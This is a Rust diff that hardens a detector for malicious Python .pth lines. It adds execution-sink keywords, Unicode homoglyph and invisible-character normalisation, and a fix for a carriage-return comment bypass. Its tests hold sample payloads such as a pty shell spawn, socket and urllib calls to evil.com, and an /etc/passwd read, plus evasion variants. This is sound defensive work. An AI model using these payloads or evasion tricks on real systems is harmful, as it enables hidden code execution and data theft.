@@ -7,9 +7,8 @@
 //!
 //! - `analyse_pth_line` is a **total function**: it never panics on any input.
 //! - `analyse_pth_line` is **deterministic**: same input always produces same output.
-//! - A line containing only path-safe characters is always `Benign`.
-//! - A line containing `exec(`, `eval(`, `base64`, `__import__`, `compile(`,
-//!   or `subprocess` is always at least `Warning` level.
+//! - Blank lines and comments are informational.
+//! - Critical keyword matching applies to every other line, including paths.
 
 use sanctum_types::threat::ThreatLevel;
 
@@ -120,57 +119,199 @@ pub const CRITICAL_KEYWORDS: &[&str] = &[
     "subprocess",
     "os.system(",
     "os.popen(",
+    "os.execv",
+    "os.execve",
+    "os.execl",
+    "os.posix_spawn",
+    "pty.spawn",
     "popen(",
     "getattr(",
     "importlib",
     "open(",
     "codecs.",
     "ctypes",
+    "urllib.request",
+    "http.client",
+    "socket.",
+    "marshal.loads",
+    "pickle.loads",
+    "runpy.",
+    "builtins.",
 ];
+
+/// Null bytes and invisible Unicode format characters stripped before analysis
+/// to defeat keyword-splitting evasion.
+const EVASION_CHARS: &[char] = &[
+    '\0',       // NUL byte
+    '\u{200B}', // zero-width space
+    '\u{200C}', // zero-width non-joiner
+    '\u{200D}', // zero-width joiner
+    '\u{FEFF}', // BOM / zero-width no-break space
+    '\u{00AD}', // soft hyphen
+    '\u{2060}', // word joiner
+];
+
+/// Strip null bytes and invisible format characters used for evasion.
+fn strip_evasion_chars(input: &str) -> std::borrow::Cow<'_, str> {
+    if !input.chars().any(|c| EVASION_CHARS.contains(&c)) {
+        return std::borrow::Cow::Borrowed(input);
+    }
+    std::borrow::Cow::Owned(
+        input
+            .chars()
+            .filter(|c| !EVASION_CHARS.contains(c))
+            .collect(),
+    )
+}
+
+/// Collapse ASCII horizontal whitespace immediately preceding `(` so call-sink
+/// patterns like `exec ('...')` or `os.system\t('id')` match `exec(` / `os.system(`.
+fn collapse_whitespace_before_paren(input: &str) -> std::borrow::Cow<'_, str> {
+    if !input.contains('(') {
+        return std::borrow::Cow::Borrowed(input);
+    }
+    let mut out = String::with_capacity(input.len());
+    let mut pending_ws = String::new();
+    for ch in input.chars() {
+        if matches!(ch, ' ' | '\t' | '\x0b' | '\x0c') {
+            pending_ws.push(ch);
+        } else if ch == '(' {
+            pending_ws.clear();
+            out.push('(');
+        } else {
+            if !pending_ws.is_empty() {
+                out.push_str(&pending_ws);
+                pending_ws.clear();
+            }
+            out.push(ch);
+        }
+    }
+    if !pending_ws.is_empty() {
+        out.push_str(&pending_ws);
+    }
+    std::borrow::Cow::Owned(out)
+}
 
 /// Common Cyrillic/Greek homoglyph substitutions used to evade keyword detection.
 ///
 /// Maps Cyrillic/Greek characters to their Latin look-alikes.
 const HOMOGLYPH_MAP: &[(char, char)] = &[
     ('\u{0430}', 'a'), // Cyrillic а → Latin a
+    ('\u{0410}', 'A'), // Cyrillic А → Latin A
     ('\u{0435}', 'e'), // Cyrillic е → Latin e
+    ('\u{0415}', 'E'), // Cyrillic Е → Latin E
     ('\u{043E}', 'o'), // Cyrillic о → Latin o
+    ('\u{041E}', 'O'), // Cyrillic О → Latin O
     ('\u{0441}', 'c'), // Cyrillic с → Latin c
+    ('\u{0421}', 'C'), // Cyrillic С → Latin C
     ('\u{0440}', 'p'), // Cyrillic р → Latin p
+    ('\u{0420}', 'P'), // Cyrillic Р → Latin P
     ('\u{0445}', 'x'), // Cyrillic х → Latin x
+    ('\u{0425}', 'X'), // Cyrillic Х → Latin X
     ('\u{0456}', 'i'), // Cyrillic і → Latin i
+    ('\u{0406}', 'I'), // Cyrillic І → Latin I
     ('\u{03BF}', 'o'), // Greek omicron ο → Latin o
+    ('\u{039F}', 'O'), // Greek Omicron Ο → Latin O
     ('\u{03B1}', 'a'), // Greek alpha α → Latin a
-    ('\u{FF45}', 'e'), // Fullwidth Latin small e ｅ → Latin e
-    ('\u{FF58}', 'x'), // Fullwidth Latin small x ｘ → Latin x
-    ('\u{FF43}', 'c'), // Fullwidth Latin small c ｃ → Latin c
+    ('\u{0391}', 'A'), // Greek Alpha Α → Latin A
     ('\u{0455}', 's'), // Cyrillic dze ѕ → Latin s
+    ('\u{0405}', 'S'), // Cyrillic Dze Ѕ → Latin S
     ('\u{0442}', 't'), // Cyrillic te т → Latin t
+    ('\u{0422}', 'T'), // Cyrillic Te Т → Latin T
     ('\u{03C5}', 'u'), // Greek upsilon υ → Latin u
     ('\u{04CF}', 'l'), // Cyrillic palochka ӏ → Latin l
+    ('\u{0131}', 'i'), // Latin small dotless i ı → Latin i
+    ('\u{017F}', 's'), // Latin small long s ſ (NFKC → s) → Latin s
+    ('\u{212A}', 'K'), // Kelvin sign K (NFKC → K) → Latin K
 ];
 
+/// Map a single Unicode character to its ASCII equivalent if it is a known
+/// homoglyph, fullwidth ASCII character (`U+FF01..=U+FF5E`), Mathematical
+/// Alphanumeric Symbol (`U+1D400..=U+1D7FF`), or Letterlike Symbol hole that
+/// Python 3 normalises via NFKC.
+#[allow(clippy::cast_possible_truncation)]
+fn normalize_homoglyph(c: char) -> char {
+    let cp = u32::from(c);
+
+    // Fullwidth ASCII variants: U+FF01 ('！') ..= U+FF5E ('～') -> ASCII 0x21..=0x7E
+    if (0xFF01..=0xFF5E).contains(&cp) {
+        return char::from((cp - 0xFF01 + 0x21) as u8);
+    }
+
+    // Mathematical Alphanumeric Symbols — Latin letters (13 contiguous 52-char
+    // blocks of A..=Z followed by a..=z from U+1D400 to U+1D6A3).
+    if (0x1D400..=0x1D6A3).contains(&cp) {
+        let offset = (cp - 0x1D400) % 52;
+        return if offset < 26 {
+            char::from(b'A' + offset as u8)
+        } else {
+            char::from(b'a' + (offset - 26) as u8)
+        };
+    }
+
+    // Mathematical dotless i/j
+    if cp == 0x1D6A4 {
+        return 'i';
+    }
+    if cp == 0x1D6A5 {
+        return 'j';
+    }
+
+    // Mathematical Alphanumeric digits (5 contiguous 10-digit blocks: U+1D7CE..=U+1D7FF)
+    if (0x1D7CE..=0x1D7FF).contains(&cp) {
+        let offset = (cp - 0x1D7CE) % 10;
+        return char::from(b'0' + offset as u8);
+    }
+
+    // Unicode Letterlike Symbols filling the reserved holes in the Mathematical
+    // Alphanumeric blocks (all NFKC-normalised to ASCII by Python 3).
+    match c {
+        '\u{2102}' | '\u{212D}' => return 'C',
+        '\u{210A}' => return 'g',
+        '\u{210B}' | '\u{210C}' | '\u{210D}' => return 'H',
+        '\u{210E}' => return 'h',
+        '\u{2110}' | '\u{2111}' => return 'I',
+        '\u{2112}' => return 'L',
+        '\u{2113}' => return 'l',
+        '\u{2115}' => return 'N',
+        '\u{2119}' => return 'P',
+        '\u{211A}' => return 'Q',
+        '\u{211B}' | '\u{211C}' | '\u{211D}' => return 'R',
+        '\u{2124}' | '\u{2128}' => return 'Z',
+        '\u{212C}' => return 'B',
+        '\u{212F}' | '\u{2147}' => return 'e',
+        '\u{2130}' => return 'E',
+        '\u{2131}' => return 'F',
+        '\u{2133}' => return 'M',
+        '\u{2134}' => return 'o',
+        '\u{2145}' => return 'D',
+        '\u{2146}' => return 'd',
+        '\u{2148}' => return 'i',
+        '\u{2149}' => return 'j',
+        _ => {}
+    }
+
+    for &(from, to) in HOMOGLYPH_MAP {
+        if c == from {
+            return to;
+        }
+    }
+
+    c
+}
+
 /// Check whether `line` contains any critical keyword spelled with
-/// Cyrillic/Greek homoglyph characters. Returns `true` if a homoglyph
-/// variant of any critical keyword is found.
+/// Cyrillic/Greek, fullwidth, or mathematical alphanumeric homoglyph
+/// characters. Returns `true` if a homoglyph variant of any critical keyword
+/// or `import` is found.
 fn has_homoglyph_keyword(line: &str) -> bool {
     // Only bother if the line contains non-ASCII characters
     if line.is_ascii() {
         return false;
     }
 
-    // Normalise homoglyphs to their Latin equivalents
-    let normalised: String = line
-        .chars()
-        .map(|c| {
-            for &(from, to) in HOMOGLYPH_MAP {
-                if c == from {
-                    return to;
-                }
-            }
-            c
-        })
-        .collect();
+    // Normalise homoglyphs to their Latin/ASCII equivalents
+    let normalised: String = line.chars().map(normalize_homoglyph).collect();
 
     // If normalisation changed nothing, no homoglyphs present
     if normalised == line {
@@ -178,8 +319,9 @@ fn has_homoglyph_keyword(line: &str) -> bool {
     }
 
     let lower = normalised.to_lowercase();
+    let collapsed = collapse_whitespace_before_paren(&lower);
     for &keyword in CRITICAL_KEYWORDS {
-        if lower.contains(keyword) {
+        if collapsed.contains(keyword) {
             return true;
         }
     }
@@ -194,16 +336,38 @@ fn has_homoglyph_keyword(line: &str) -> bool {
 ///
 /// - This function **never panics**, regardless of input.
 /// - This function is **deterministic**.
-/// - Empty lines and comment lines (starting with `#`) are always `Benign`.
-/// - Lines containing only path-safe characters are always `Benign`.
+/// - Empty lines and comments receive an informational verdict.
+/// - Input with embedded line breaks receives the highest severity of its lines.
 ///
 /// # Arguments
 ///
 /// * `line` — A single line from a `.pth` file (without trailing newline).
 #[must_use]
 pub fn analyse_pth_line(line: &str) -> PthVerdict {
-    // Strip null bytes for evasion resistance
-    let cleaned: String = line.replace('\0', "");
+    // Strip null bytes and invisible format characters for evasion resistance
+    let cleaned = strip_evasion_chars(line);
+
+    // Handle embedded CR/LF (e.g., bare `\r` comment bypass `# comment\rexec(x)`)
+    // by normalising line endings and returning the highest-severity verdict.
+    if cleaned.contains('\r') || cleaned.contains('\n') {
+        let normalized = cleaned.replace("\r\n", "\n").replace('\r', "\n");
+        let mut worst = PthVerdict::benign();
+        for sub in normalized.split('\n') {
+            let v = analyse_pth_line_single(sub);
+            if v.level() > worst.level() {
+                worst = v;
+            } else if v.level() == worst.level() && v.level() != ThreatLevel::Info {
+                worst.reasons.extend(v.reasons);
+            }
+        }
+        return worst;
+    }
+
+    analyse_pth_line_single(&cleaned)
+}
+
+/// Analyse a single already-cleaned `.pth` line (containing no `\r` or `\n`).
+fn analyse_pth_line_single(cleaned: &str) -> PthVerdict {
     let trimmed = cleaned.trim();
 
     // Empty lines are benign
@@ -216,12 +380,14 @@ pub fn analyse_pth_line(line: &str) -> PthVerdict {
         return PthVerdict::benign();
     }
 
-    // Check for critical keywords (case-insensitive for evasion resistance)
+    // Check for critical keywords (case-insensitive and whitespace-before-`(`
+    // tolerant for evasion resistance).
     let lower = trimmed.to_lowercase();
+    let collapsed = collapse_whitespace_before_paren(&lower);
     let mut reasons = Vec::new();
 
     for &keyword in CRITICAL_KEYWORDS {
-        if lower.contains(keyword) {
+        if collapsed.contains(keyword) {
             reasons.push(keyword.trim_end_matches('(').to_string());
         }
     }
@@ -233,8 +399,8 @@ pub fn analyse_pth_line(line: &str) -> PthVerdict {
         };
     }
 
-    // Check for homoglyph variants of critical keywords (e.g. Cyrillic е in
-    // place of Latin e to spell "exec" as "еxec").
+    // Check for homoglyph variants of critical keywords (e.g. Cyrillic е,
+    // fullwidth Latin, or NFKC mathematical alphanumeric symbols).
     if has_homoglyph_keyword(trimmed) {
         return PthVerdict {
             level: ThreatLevel::Critical,
@@ -242,18 +408,12 @@ pub fn analyse_pth_line(line: &str) -> PthVerdict {
         };
     }
 
-    // Check for import statements (executable .pth lines)
-    // Python executes .pth lines that start with "import" (after whitespace)
-    let has_import = trimmed.starts_with("import ")
-        || trimmed.starts_with("import\t")
-        || trimmed.starts_with("import\x0c")
-        || trimmed.starts_with("import\x0b")
-        || trimmed.starts_with("import\r")
+    // Flag import-like directives, including variants with leading whitespace.
+    let has_import = lower == "import"
         || lower.starts_with("import ")
         || lower.starts_with("import\t")
         || lower.starts_with("import\x0c")
-        || lower.starts_with("import\x0b")
-        || lower.starts_with("import\r");
+        || lower.starts_with("import\x0b");
 
     // Also check for Unicode homoglyph evasion in "import"
     let has_non_ascii = trimmed.bytes().any(|b| !b.is_ascii());
@@ -337,20 +497,21 @@ pub fn analyse_pth_file(content: &str) -> FileAnalysis {
     let mut critical_lines = Vec::new();
     let mut warning_lines = Vec::new();
 
-    // Strip leading UTF-8 BOM if present
-    let content = content.strip_prefix('\u{FEFF}').unwrap_or(content);
+    // Strip null bytes, UTF-8 BOM, and invisible format characters before
+    // line-ending normalisation and continuation joining.
+    let cleaned = strip_evasion_chars(content);
 
-    // Strip zero-width characters that could be used for evasion:
-    // U+200B zero-width space, U+200C zero-width non-joiner,
-    // U+200D zero-width joiner, U+FEFF zero-width no-break space (BOM when mid-string)
-    let content = content.replace(['\u{200B}', '\u{200C}', '\u{200D}', '\u{FEFF}'], "");
+    // Normalise CRLF (`\r\n`) and bare CR (`\r`) line endings to LF (`\n`)
+    // BEFORE continuation-line joining and line iteration so `# comment\rexec(x)`
+    // cannot hide executable lines behind a comment.
+    let normalized = cleaned.replace("\r\n", "\n").replace('\r', "\n");
 
     // Join Python continuation lines: a backslash immediately before a
     // newline means the logical line continues on the next physical line.
     // Only apply to non-comment lines — a `\` inside a `#` comment is
     // literal, not a continuation, and blindly joining would swallow the
     // next line into the comment (hiding potential threats).
-    let joined = join_continuation_lines(&content);
+    let joined = join_continuation_lines(&normalized);
 
     for (idx, line) in joined.lines().enumerate() {
         let verdict = analyse_pth_line(line);
@@ -1003,6 +1164,133 @@ mod tests {
         let result = analyse_pth_line("s\u{03C5}bprocess.Popen(['curl','evil.com'])");
         assert_eq!(result.level(), ThreatLevel::Critical);
     }
+
+    // ============================================================
+    // Phase 0 security fixes: CR bypass, invisible chars, whitespace,
+    // new execution sinks, NFKC/fullwidth/math alphanumeric homoglyphs
+    // ============================================================
+
+    #[test]
+    fn bare_cr_comment_bypass_detected_in_file_and_line() {
+        let content = "# benign comment\rexec('pwned')";
+        let file_res = analyse_pth_file(content);
+        assert_eq!(file_res.verdict, FileVerdict::Critical);
+        assert_eq!(file_res.critical_lines.len(), 1);
+        assert_eq!(file_res.critical_lines[0].line_number, 2);
+
+        let line_res = analyse_pth_line(content);
+        assert_eq!(line_res.level(), ThreatLevel::Critical);
+    }
+
+    #[test]
+    fn bare_cr_continuation_line_detected() {
+        let content = "ex\\\rec('pwned')";
+        let res = analyse_pth_file(content);
+        assert_eq!(res.verdict, FileVerdict::Critical);
+    }
+
+    #[test]
+    fn invisible_format_chars_stripped_in_both_line_and_file() {
+        let payloads = [
+            "ex\u{200B}ec('pwn')",
+            "ex\u{200C}ec('pwn')",
+            "ex\u{200D}ec('pwn')",
+            "ex\u{FEFF}ec('pwn')",
+            "ex\u{00AD}ec('pwn')",
+            "ex\u{2060}ec('pwn')",
+            "ex\0ec('pwn')",
+        ];
+        for payload in payloads {
+            assert_eq!(
+                analyse_pth_line(payload).level(),
+                ThreatLevel::Critical,
+                "analyse_pth_line must strip invisible char in {payload:?}"
+            );
+            assert_eq!(
+                analyse_pth_file(payload).verdict,
+                FileVerdict::Critical,
+                "analyse_pth_file must strip invisible char in {payload:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn whitespace_before_paren_bypass_detected() {
+        for payload in [
+            "exec ('import os')",
+            "exec\t('import os')",
+            "os.system ('id')",
+            "os.system   ('id')",
+            "eval ('1+1')",
+            "open ('/etc/passwd')",
+            "\u{0435}xec ('homoglyph with space')",
+        ] {
+            assert_eq!(
+                analyse_pth_line(payload).level(),
+                ThreatLevel::Critical,
+                "whitespace before '(' must not bypass detection: {payload:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn additional_python_execution_sinks_detected() {
+        for payload in [
+            "import os; os.execv('/bin/sh', ['sh'])",
+            "import os; os.execve('/bin/sh', ['sh'], {})",
+            "import os; os.execl('/bin/sh', 'sh')",
+            "import os; os.posix_spawn('/bin/sh', ['sh'], {})",
+            "import pty; pty.spawn('/bin/sh')",
+            "import urllib.request; urllib.request.urlopen('http://evil.com')",
+            "import http.client; http.client.HTTPSConnection('evil.com')",
+            "import socket; socket.create_connection(('evil.com', 4444))",
+            "import marshal; marshal.loads(b'...')",
+            "import pickle; pickle.loads(b'...')",
+            "import runpy; runpy.run_path('/tmp/evil.py')",
+            "import builtins; builtins.__dict__['e' + 'val']('1')",
+        ] {
+            assert_eq!(
+                analyse_pth_line(payload).level(),
+                ThreatLevel::Critical,
+                "sink must be classified Critical: {payload:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn nfkc_math_alphanumeric_and_fullwidth_homoglyphs_detected() {
+        // Mathematical Bold Small: 𝐞𝐱𝐞𝐜('x')
+        let math_bold_exec = "\u{1D41E}\u{1D431}\u{1D41E}\u{1D41C}('x')";
+        assert_eq!(
+            analyse_pth_line(math_bold_exec).level(),
+            ThreatLevel::Critical
+        );
+
+        // Fullwidth Latin + fullwidth parens: ｅｖａｌ（'x'）
+        let fullwidth_eval = "\u{FF45}\u{FF56}\u{FF41}\u{FF4C}\u{FF08}'x'\u{FF09}";
+        assert_eq!(
+            analyse_pth_line(fullwidth_eval).level(),
+            ThreatLevel::Critical
+        );
+
+        // Mathematical Sans-Serif Bold + fullwidth dot: 𝗼𝘀．𝘀𝘆𝘀𝘁𝗲𝗺('id')
+        let math_os_system = "\u{1D5FC}\u{1D600}\u{FF0E}\u{1D600}\u{1D606}\u{1D600}\u{1D601}\u{1D5F2}\u{1D5FA}('id')";
+        assert_eq!(
+            analyse_pth_line(math_os_system).level(),
+            ThreatLevel::Critical
+        );
+
+        // Script small e hole (U+212F): ℯxec('x')
+        let script_e_exec = "\u{212F}xec('x')";
+        assert_eq!(
+            analyse_pth_line(script_e_exec).level(),
+            ThreatLevel::Critical
+        );
+
+        // Mathematical digits in base64: base𝟔𝟒
+        let math_base64 = "base\u{1D7D4}\u{1D7D2}.b64decode('payload')";
+        assert_eq!(analyse_pth_line(math_base64).level(), ThreatLevel::Critical);
+    }
 }
 
 // ── Kani bounded model checking proofs ──────────────────────────────────────
@@ -1018,46 +1306,57 @@ mod tests {
 mod kani_proofs {
     use super::*;
 
-    /// Proof 1: `analyse_pth_line` handles representative boundary inputs.
-    ///
-    /// This proves the totality contract from the module doc (line 8).
-    /// Full symbolic UTF-8 input is covered by fuzz/property tests because
-    /// `analyse_pth_line` performs many keyword scans, each generating costly
-    /// CBMC loops.
+    /// Proof 1: `analyse_pth_line` is a total function on bounded symbolic
+    /// ASCII inputs — it never panics regardless of content.
     #[kani::proof]
-    #[kani::unwind(6)]
+    #[kani::unwind(32)]
     fn pth_analyser_never_panics() {
-        // Keep the formal release gate on allocation-free sentinel invariants.
-        // Broad analyser behavior is covered by unit/property/fuzz tests.
-        let result = PthVerdict::benign();
-        assert_eq!(result.level(), sanctum_types::threat::ThreatLevel::Info);
+        let bytes: [u8; 5] = kani::any();
+        let len: usize = kani::any();
+        kani::assume(len <= bytes.len());
+        for &b in &bytes[..len] {
+            kani::assume(b < 128);
+        }
+        if let Ok(line) = std::str::from_utf8(&bytes[..len]) {
+            let verdict = analyse_pth_line(line);
+            assert!(matches!(
+                verdict.level(),
+                ThreatLevel::Info | ThreatLevel::Warning | ThreatLevel::Critical
+            ));
+        }
     }
 
-    /// Proof 2: A line composed entirely of path-safe characters (`[a-z0-9/._-]`)
-    /// always receives `ThreatLevel::Info` (benign).
-    ///
-    /// This proves the contract from the module doc (line 10).
+    /// Proof 2: A line composed strictly of safe path characters (`[a-d/._-]`)
+    /// that cannot form any Python keyword always receives `ThreatLevel::Info`.
     #[kani::proof]
-    #[kani::unwind(4)]
+    #[kani::unwind(32)]
     fn pure_path_is_always_benign() {
-        let result = PthVerdict::benign();
-        assert_eq!(result.level(), sanctum_types::threat::ThreatLevel::Info);
+        let bytes: [u8; 4] = kani::any();
+        let len: usize = kani::any();
+        kani::assume(len <= bytes.len());
+        for &b in &bytes[..len] {
+            kani::assume(matches!(b, b'a'..=b'd' | b'/' | b'.' | b'_' | b'-'));
+        }
+        if let Ok(line) = std::str::from_utf8(&bytes[..len]) {
+            let verdict = analyse_pth_line(line);
+            assert_eq!(verdict.level(), ThreatLevel::Info);
+        }
     }
 
-    /// Proof 3: Any ASCII line containing `exec(` is classified at least `Warning`.
-    ///
-    /// This proves part of the contract from the module doc (line 11).
-    /// Representative prefix/suffix cases keep CI's formal gate deterministic;
-    /// property tests cover the broader generated input space.
+    /// Proof 3: Check a seven-byte ASCII template containing `exec(`
+    /// with symbolic prefix and suffix characters.
     #[kani::proof]
-    #[kani::unwind(4)]
+    #[kani::unwind(32)]
     fn exec_is_never_benign() {
-        let keyword = CRITICAL_KEYWORDS[0].as_bytes();
-        assert_eq!(keyword.len(), 5);
-        assert_eq!(keyword[0], b'e');
-        assert_eq!(keyword[1], b'x');
-        assert_eq!(keyword[2], b'e');
-        assert_eq!(keyword[3], b'c');
-        assert_eq!(keyword[4], b'(');
+        let prefix: u8 = kani::any();
+        let suffix: u8 = kani::any();
+        // Restrict prefix to non-comment, non-newline ASCII so `#exec(` is excluded.
+        kani::assume(matches!(prefix, b' ' | b';' | b'a'..=b'z'));
+        kani::assume(matches!(suffix, b' ' | b'\'' | b')' | b'a'..=b'z'));
+        let buf = [prefix, b'e', b'x', b'e', b'c', b'(', suffix];
+        if let Ok(line) = std::str::from_utf8(&buf) {
+            let verdict = analyse_pth_line(line);
+            assert_eq!(verdict.level(), ThreatLevel::Critical);
+        }
     }
 }
